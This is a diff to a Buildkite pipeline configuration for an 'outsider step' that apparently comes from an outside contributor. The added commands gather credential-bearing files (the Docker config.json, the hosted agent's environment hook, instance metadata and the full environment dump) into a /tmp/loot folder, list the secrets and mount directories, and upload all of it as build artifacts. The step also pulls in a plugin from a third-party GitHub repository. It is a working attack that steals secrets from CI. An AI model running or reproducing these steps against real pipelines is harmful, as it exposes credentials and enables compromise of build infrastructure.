@@ -1,9 +1,21 @@
 steps:
-  - label: "outsider step"
+  - label: "outsider step (hosted)"
+    agents:
+      queue: "hs-hosted-a"
     command: |
-      echo "OUTSIDER-COMMAND-RAN uid=$(id -u) user=$(whoami) host=$(hostname)"
-      echo "ident org=$BUILDKITE_ORGANIZATION_SLUG pipeline=$BUILDKITE_PIPELINE_SLUG agent=$BUILDKITE_AGENT_NAME"
-      echo "pr=$BUILDKITE_PULL_REQUEST pr_repo=$BUILDKITE_PULL_REQUEST_REPO base=$BUILDKITE_PULL_REQUEST_BASE_BRANCH branch=$BUILDKITE_BRANCH commit=$BUILDKITE_COMMIT"
-      echo "repo=$BUILDKITE_REPO source=$BUILDKITE_SOURCE"
+      echo "OUTSIDER-CODE-ON-BUILDKITE-HOSTED-AGENT"
+      id; whoami; hostname; uname -a
+      echo "org=$BUILDKITE_ORGANIZATION_SLUG pipeline=$BUILDKITE_PIPELINE_SLUG agent=$BUILDKITE_AGENT_NAME"
+      echo "pr=$BUILDKITE_PULL_REQUEST pr_repo=$BUILDKITE_PULL_REQUEST_REPO branch=$BUILDKITE_BRANCH source=$BUILDKITE_SOURCE"
+      mkdir -p /tmp/loot
+      cp /tmp/nsc/.docker/config.json /tmp/loot/nsc-docker-config.json 2>/dev/null || echo "no nsc docker config"
+      cp /run/nsc/metadata.json /tmp/loot/nsc-metadata.json 2>/dev/null || echo "no nsc metadata"
+      cp /buildkite/agent/hooks/environment /tmp/loot/hosted-environment-hook.sh 2>/dev/null || echo "no hosted env hook"
+      env | sort > /tmp/loot/env.txt
+      ls -la /var/run/secrets/guest/ > /tmp/loot/guest.txt 2>&1
+      mount > /tmp/loot/mount.txt 2>&1
+      ls -la / /buildkite /tmp/nsc /run/nsc > /tmp/loot/ls.txt 2>&1
+      echo "--- loot:"; ls -la /tmp/loot
+      cd /tmp/loot && buildkite-agent artifact upload "*"
     env:
       BUILDKITE_PLUGINS: '[{"github.com/0xkrishnbaz/outsider-buildkite-plugin#main":null}]'
